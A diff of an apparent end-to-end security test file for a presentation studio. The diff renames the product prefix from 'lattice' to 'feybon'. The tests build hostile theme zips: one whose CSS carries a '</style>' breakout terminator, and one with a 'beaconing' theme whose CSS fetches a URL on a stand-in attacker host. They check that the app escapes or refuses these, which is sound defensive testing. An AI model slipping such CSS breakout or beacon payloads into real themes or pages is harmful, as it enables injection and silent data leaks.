@@ -22,7 +22,7 @@ import { CHROME, expect, expectNotice, gotoStudio, openInspector, test } from '.
 const ATTACKER = 'attacker.invalid';
 const THEME_NAME = 'hostile';
 
-/** A `.lattice-theme.zip` whose CSS carries the element terminator, built with the same
+/** A `.feybon-theme.zip` whose CSS carries the element terminator, built with the same
  *  JSZip + manifest shape `packTheme` writes — so this is the real ingest, not a stub. */
 async function hostileThemeZip(): Promise<Buffer> {
 	const { default: JSZip } = await import('jszip');
@@ -40,7 +40,7 @@ async function hostileThemeZip(): Promise<Buffer> {
 	zip.file(
 		'manifest.json',
 		JSON.stringify({
-			format: 'lattice-asset/1',
+			format: 'feybon-asset/1',
 			kind: 'theme',
 			items: [
 				{
@@ -63,7 +63,7 @@ test('an imported theme cannot break out of the preview `<style>` (#1458, #1718)
 		return route.fulfill({ status: 200, contentType: 'text/css', body: '' });
 	});
 	// Force the INLINE sheet delivery. Since #2185 the theme CSS normally reaches the frame as a
-	// shared blob `<link id="lattice-sheet">` (`sharedSheetHref`, single-slide-render.ts), which
+	// shared blob `<link id="feybon-sheet">` (`sharedSheetHref`, single-slide-render.ts), which
 	// cannot be broken out of — RAWTEXT is a property of the `<style>` element. The inline
 	// `<style>` fallback, taken when `URL.createObjectURL` fails, is the only delivery where the
 	// guard matters, and with the link in play no `<style>` carried the CSS, so the arms below
@@ -84,7 +84,7 @@ test('an imported theme cannot break out of the preview `<style>` (#1458, #1718)
 	// The Library's OWN input. The panel loads on first open (#2402), so a bare `.first()`
 	// resolved to the Studio's always-mounted deck opener before the Library had landed.
 	await page.locator('[data-testid="library-import-input"]').setInputFiles({
-		name: `${THEME_NAME}.lattice-theme.zip`,
+		name: `${THEME_NAME}.feybon-theme.zip`,
 		mimeType: 'application/zip',
 		buffer: await hostileThemeZip(),
 	});
@@ -141,7 +141,7 @@ test('an imported theme cannot break out of the preview `<style>` (#1458, #1718)
 	//
 	// The srcdoc BUILD path — the one that parses the stylesheet as HTML, and the only one
 	// where a breakout is possible — was measured by hand rather than pinned here: with a
-	// hostile theme active at frame build, `style#lattice-theme` carries the escaped
+	// hostile theme active at frame build, `style#feybon-theme` carries the escaped
 	// terminator and no live one; with the guard removed from single-slide-render.ts, the
 	// escape is gone and a live `</style>` appears. Driving that state from a cold reload
 	// proved unreliable in this harness (the pinned theme is not re-applied deterministically),
@@ -193,12 +193,12 @@ async function mixedBundleZip(): Promise<Buffer> {
 	const zip = new JSZip();
 	const beacon = [
 		'/* @theme beaconing */',
-		"@import 'lattice';",
+		"@import 'feybon';",
 		`:root[data-palette="beaconing"]{--bg:#101014;--fg:#f4f4f5;--accent:#2f6feb;--leak:url(https://${BEACON}/?deck)}`,
 	].join('\n');
 	const clean = [
 		'/* @theme wholesome */',
-		"@import 'lattice';",
+		"@import 'feybon';",
 		':root[data-palette="wholesome"]{--bg:#fffdf7;--fg:#141414;--accent:#2f6feb}',
 	].join('\n');
 	zip.file('beaconing.css', beacon);
@@ -206,7 +206,7 @@ async function mixedBundleZip(): Promise<Buffer> {
 	zip.file(
 		'manifest.json',
 		JSON.stringify({
-			format: 'lattice-asset/1',
+			format: 'feybon-asset/1',
 			kind: 'bundle',
 			items: [
 				{ kind: 'theme', name: 'beaconing', label: 'Beaconing', essentials: { bg: '#101014', fg: '#f4f4f5', accent: '#2f6feb' }, css: 'beaconing.css' },
@@ -227,7 +227,7 @@ test('an imported theme whose CSS reaches off the device is refused, and a clean
 	await gotoStudio(page);
 	await page.getByRole('button', { name: CHROME.library }).click();
 	await page.locator('[data-testid="library-import-input"]').setInputFiles({
-		name: 'mixed.lattice-assets.zip',
+		name: 'mixed.feybon-assets.zip',
 		mimeType: 'application/zip',
 		buffer: await mixedBundleZip(),
 	});
